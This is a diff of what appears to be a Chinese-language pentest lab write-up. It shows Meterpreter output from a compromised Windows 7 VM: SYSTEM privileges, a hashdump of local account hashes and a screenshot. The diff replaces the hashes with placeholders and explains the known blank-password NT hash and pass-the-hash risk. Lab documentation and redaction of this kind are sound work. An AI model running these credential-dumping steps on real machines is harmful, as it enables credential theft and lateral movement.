@@ -118,14 +118,15 @@ meterpreter > getuid
 Server username: NT AUTHORITY\SYSTEM
 
 meterpreter > hashdump
-Administrator:500:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
-csy:1001:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
-Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
-HomeGroupUser$:1002:aad3b435b51404eeaad3b435b51404ee:057f0143ad101be1a4b925e99de821a2:::
+Administrator:500:<LM-hash>:<NT-hash>:::
+csy:1001:<LM-hash>:<NT-hash>:::
+Guest:501:<LM-hash>:<NT-hash>:::
+HomeGroupUser$:1002:<LM-hash>:<NT-hash>:::
 
 meterpreter > screenshot
 Screenshot saved to: /home/kali/Desktop/NijXrkpN.jpeg
 
-备注：hashdump 中 Administrator 与 csy 的哈希段 31d6cfe0d16ae931b73c59d7e0c089c0
-为空口令对应的 NTLM 哈希（实验环境设置了空口令），真实环境中该值通常非空，
-但同样可被离线破解或用于哈希传递攻击。
+备注：为保护凭据信息，公开仓库中的 LM/NT 哈希值已替换为 <LM-hash>:<NT-hash> 占位符。
+实验靶机为一次性 Windows 7 虚拟机，Administrator 与 csy 使用空口令，
+对应 NT 哈希为 31d6cfe0d16ae931b73c59d7e0c089c0（空口令的已知值）。
+真实环境中哈希通常非空，但仍可能被离线破解或用于哈希传递攻击。
